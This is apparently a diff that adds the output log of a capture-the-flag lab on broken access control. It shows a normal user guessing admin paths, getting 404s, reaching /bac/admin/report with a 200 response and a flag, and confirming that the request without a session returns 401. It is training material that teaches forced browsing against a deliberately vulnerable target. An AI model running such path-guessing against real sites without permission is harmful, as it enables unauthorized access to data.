@@ -1,0 +1,17 @@
+[*] Dashboard as a normal user (no admin link)
+    dashboard: <p>Hi player (user)</p>
+[*] Guess admin paths (from JS, robots, naming patterns) and request them directly
+    /bac/admin           -> 404 <!doctype html>
+<html lang=en>
+<title>404 Not Found</title>
+<h1>Not Found</h1>
+<
+    /bac/admin/users     -> 404 <!doctype html>
+<html lang=en>
+<title>404 Not Found</title>
+<h1>Not Found</h1>
+<
+    /bac/admin/report    -> 200 {"flag":"FLAG{hidden_button_is_not_authorization}","report":"quarterly numbers"}
+[*] Same request without any session, to see what the server actually checks
+    no session: 401
+[+] FLAG: FLAG{hidden_button_is_not_authorization}
